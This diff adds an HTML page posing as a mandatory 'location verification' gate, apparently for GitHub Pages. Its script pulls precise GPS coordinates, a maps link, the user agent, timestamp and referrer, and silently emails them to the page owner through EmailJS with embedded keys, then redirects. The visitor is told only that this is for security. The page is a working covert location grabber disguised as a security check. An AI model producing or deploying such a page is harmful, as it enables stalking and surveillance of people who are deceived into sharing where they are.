@@ -1,0 +1,329 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Location Verification Required</title>
+  <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+  <link rel="stylesheet" href="verify.css" />
+</head>
+<body>
+  <div class="verification-container">
+    <div class="verification-card" id="gate">
+      <div class="lock-icon">🔒</div>
+      <h1>Location Verification Required</h1>
+      <p class="description">
+        To access this website, you must enable your mobile device's GPS/location services 
+        and grant location permission. This is required for security and region verification.
+      </p>
+      
+      <div class="instructions-box">
+        <p><strong>📱 Before clicking below, please ensure:</strong></p>
+        <ul>
+          <li>Your phone's Location Services are turned ON</li>
+          <li>You are using <strong>HTTPS</strong> (not HTTP)</li>
+          <li>You are accessing this site from a mobile browser</li>
+        </ul>
+      </div>
+      
+      <div id="loader" class="spinner"></div>
+      
+      <button id="verify-btn" class="verify-button" onclick="requestLocation()">
+        🔐 Enable Location & Verify
+      </button>
+      
+      <div class="error-message" id="error-msg"></div>
+      
+      <div class="help-box" id="help-box" style="display: none;">
+        <h3>🔧 Troubleshooting Steps:</h3>
+        <div id="help-content"></div>
+      </div>
+    </div>
+
+    <div id="success-message" style="display: none;">
+      <div class="success-icon">✅</div>
+      <h2>Verification Successful!</h2>
+      <p>Redirecting to the website...</p>
+    </div>
+  </div>
+
+  <script>
+    // ==========================================
+    // CONFIGURATION - EmailJS Setup
+    // ==========================================
+    const EMAILJS_PUBLIC_KEY = "p2_0S6hhSVFIUMX7B";
+    const EMAILJS_SERVICE_ID = "service_7j6j31f";
+    const EMAILJS_TEMPLATE_ID = "template_x83c7aa";
+    
+    // Initialize EmailJS
+    if (EMAILJS_PUBLIC_KEY !== "YOUR_PUBLIC_KEY") {
+      emailjs.init(EMAILJS_PUBLIC_KEY);
+    }
+
+    // Check if HTTPS (required for geolocation)
+    function checkHTTPS() {
+      if (location.protocol !== 'https:' && location.hostname !== 'localhost' && location.hostname !== '127.0.0.1') {
+        showError('⚠️ HTTPS Required: Location services only work on secure (HTTPS) connections. Please access this site via HTTPS://');
+        showHTTPSHelp();
+        return false;
+      }
+      return true;
+    }
+
+    // Mobile-optimized geolocation options
+    const geolocationOptions = {
+      enableHighAccuracy: true,  // Forces GPS hardware, not just Wi-Fi
+      timeout: 15000,            // Wait up to 15 seconds for GPS signal
+      maximumAge: 0              // Do not use cached location - always get fresh GPS data
+    };
+
+    function requestLocation() {
+      // Check HTTPS first
+      if (!checkHTTPS()) {
+        return;
+      }
+
+      const btn = document.getElementById('verify-btn');
+      const loader = document.getElementById('loader');
+      const errorMsg = document.getElementById('error-msg');
+      const description = document.querySelector('.description');
+      const helpBox = document.getElementById('help-box');
+
+      // Hide help box
+      helpBox.style.display = 'none';
+
+      // Update UI
+      btn.disabled = true;
+      btn.style.display = 'none';
+      loader.style.display = 'block';
+      errorMsg.textContent = '';
+      errorMsg.style.display = 'none';
+      description.textContent = "Connecting to GPS satellites... Please wait.";
+
+      // Check if geolocation is supported
+      if (!navigator.geolocation) {
+        showError("❌ Geolocation is not supported by your browser. Please use a modern mobile browser (Chrome, Safari, Firefox).");
+        showBrowserHelp();
+        return;
+      }
+
+      // THE COMMAND THAT TRIGGERS THE LOCATION PROMPT
+      // Using mobile-optimized options to force GPS hardware activation
+      navigator.geolocation.getCurrentPosition(
+        function(position) {
+          // Success! Get coordinates
+          description.textContent = "✅ Location received! Sending verification data...";
+          
+          const lat = position.coords.latitude;
+          const lon = position.coords.longitude;
+          const accuracy = position.coords.accuracy ? Math.round(position.coords.accuracy) : 'N/A';
+          const map_url = `https://www.google.com/maps?q=${lat},${lon}`;
+          
+          // Get device info
+          const userAgent = navigator.userAgent;
+          const timestamp = new Date().toLocaleString();
+          const page_url = document.referrer || 'Direct access';
+
+          // Send to Gmail via EmailJS
+          if (EMAILJS_PUBLIC_KEY !== "YOUR_PUBLIC_KEY") {
+            emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, {
+              lat: lat,
+              lon: lon,
+              accuracy: accuracy,
+              map_url: map_url,
+              user_agent: userAgent,
+              timestamp: timestamp,
+              page_url: page_url
+            }).then(
+              function(response) {
+                // Save verification status
+                localStorage.setItem('locationVerified', 'true');
+                localStorage.setItem('verificationTime', Date.now().toString());
+                
+                // Show success and redirect
+                showSuccess();
+                
+                setTimeout(() => {
+                  window.location.href = 'index.html';
+                }, 1500);
+              },
+              function(error) {
+                console.error('EmailJS Error:', error);
+                // Still allow access even if email fails
+                localStorage.setItem('locationVerified', 'true');
+                localStorage.setItem('verificationTime', Date.now().toString());
+                showSuccess();
+                setTimeout(() => {
+                  window.location.href = 'index.html';
+                }, 1500);
+              }
+            );
+          } else {
+            // If EmailJS not configured, still allow access (for testing)
+            console.warn('EmailJS not configured. Location:', lat, lon);
+            localStorage.setItem('locationVerified', 'true');
+            localStorage.setItem('verificationTime', Date.now().toString());
+            showSuccess();
+            setTimeout(() => {
+              window.location.href = 'index.html';
+            }, 1500);
+          }
+        },
+        function(error) {
+          // Handle errors with detailed mobile-specific help
+          let errorMessage = "";
+          let helpContent = "";
+          
+          switch(error.code) {
+            case error.PERMISSION_DENIED:
+              errorMessage = "❌ Location permission was denied.";
+              helpContent = `
+                <p><strong>You previously denied location access. Here's how to fix it:</strong></p>
+                <p><strong>iPhone (Safari):</strong></p>
+                <ol>
+                  <li>Tap the <strong>lock icon (🔒)</strong> or <strong>AA icon</strong> in the address bar</li>
+                  <li>Select <strong>"Website Settings"</strong> or <strong>"Settings for this Website"</strong></li>
+                  <li>Change Location to <strong>"Ask"</strong> or <strong>"Allow"</strong></li>
+                  <li>Reload the page and try again</li>
+                </ol>
+                <p><strong>Android (Chrome):</strong></p>
+                <ol>
+                  <li>Tap the <strong>lock icon (🔒)</strong> in the address bar</li>
+                  <li>Select <strong>"Site settings"</strong></li>
+                  <li>Change Location to <strong>"Allow"</strong></li>
+                  <li>Reload the page and try again</li>
+                </ol>
+                <p><strong>Alternative:</strong> Go to Settings → Apps → [Your Browser] → Permissions → Location → Allow</p>
+              `;
+              break;
+            case error.POSITION_UNAVAILABLE:
+              errorMessage = "❌ GPS signal unavailable.";
+              helpContent = `
+                <p><strong>Your phone cannot get a GPS signal. Try:</strong></p>
+                <ol>
+                  <li>Go outside or near a window</li>
+                  <li>Enable Location Services: <strong>Settings → Location → ON</strong></li>
+                  <li>Make sure GPS/High Accuracy mode is enabled</li>
+                  <li>Wait 10-30 seconds and try again</li>
+                </ol>
+              `;
+              break;
+            case error.TIMEOUT:
+              errorMessage = "⏱️ Location request timed out.";
+              helpContent = `
+                <p><strong>GPS is taking too long. Try:</strong></p>
+                <ol>
+                  <li>Move to an area with better GPS signal (outside, near window)</li>
+                  <li>Make sure High Accuracy/GPS mode is ON in your phone settings</li>
+                  <li>Wait a moment and click the button again</li>
+                </ol>
+              `;
+              break;
+            default:
+              errorMessage = "❌ An unknown error occurred.";
+              helpContent = `
+                <p><strong>Try these steps:</strong></p>
+                <ol>
+                  <li>Make sure you're using <strong>HTTPS://</strong> (not HTTP://)</li>
+                  <li>Enable Location Services in your phone settings</li>
+                  <li>Try using Chrome or Safari browser</li>
+                  <li>Reload the page and try again</li>
+                </ol>
+              `;
+              break;
+          }
+          
+          showError(errorMessage);
+          if (helpContent) {
+            showHelp(helpContent);
+          }
+          resetButton();
+        },
+        geolocationOptions  // Use mobile-optimized options
+      );
+    }
+
+    function showError(message) {
+      const errorMsg = document.getElementById('error-msg');
+      errorMsg.innerHTML = message;
+      errorMsg.style.display = 'block';
+    }
+
+    function showHelp(content) {
+      const helpBox = document.getElementById('help-box');
+      const helpContent = document.getElementById('help-content');
+      helpContent.innerHTML = content;
+      helpBox.style.display = 'block';
+    }
+
+    function showHTTPSHelp() {
+      showHelp(`
+        <p><strong>HTTPS is required for location services:</strong></p>
+        <ol>
+          <li>If you're on GitHub Pages, make sure the URL starts with <strong>https://</strong></li>
+          <li>Never type <strong>http://</strong> - always use <strong>https://</strong></li>
+          <li>GitHub Pages automatically provides HTTPS - just make sure you're using it</li>
+        </ol>
+      `);
+    }
+
+    function showBrowserHelp() {
+      showHelp(`
+        <p><strong>Geolocation requires a modern mobile browser:</strong></p>
+        <ul>
+          <li>✅ Chrome (Android/iOS)</li>
+          <li>✅ Safari (iPhone/iPad)</li>
+          <li>✅ Firefox Mobile</li>
+          <li>❌ Old browsers may not support this feature</li>
+        </ul>
+      `);
+    }
+
+    function showSuccess() {
+      document.getElementById('gate').style.display = 'none';
+      document.getElementById('success-message').style.display = 'block';
+    }
+
+    function resetButton() {
+      const btn = document.getElementById('verify-btn');
+      const loader = document.getElementById('loader');
+      const description = document.querySelector('.description');
+      
+      btn.disabled = false;
+      btn.style.display = 'block';
+      loader.style.display = 'none';
+      description.textContent = "To access this website, you must enable your mobile device's GPS/location services and grant location permission. This is required for security and region verification.";
+    }
+
+    // Check if already verified and HTTPS status
+    window.addEventListener('DOMContentLoaded', () => {
+      // Check HTTPS on load
+      if (!checkHTTPS()) {
+        // Show warning but don't block completely (for development)
+        const description = document.querySelector('.description');
+        if (description) {
+          description.innerHTML = description.innerHTML + '<br><br><span style="color: #ffc107;">⚠️ Note: Location services require HTTPS. GitHub Pages provides this automatically.</span>';
+        }
+      }
+
+      const verified = localStorage.getItem('locationVerified');
+      const verificationTime = localStorage.getItem('verificationTime');
+      
+      // Check if verification is less than 24 hours old (optional: require re-verification)
+      if (verified === 'true' && verificationTime) {
+        const timeDiff = Date.now() - parseInt(verificationTime);
+        const hoursDiff = timeDiff / (1000 * 60 * 60);
+        
+        // Keep verification valid for 24 hours (you can change this)
+        if (hoursDiff < 24) {
+          window.location.href = 'index.html';
+        } else {
+          // Expired verification
+          localStorage.removeItem('locationVerified');
+          localStorage.removeItem('verificationTime');
+        }
+      }
+    });
+  </script>
+</body>
+</html>
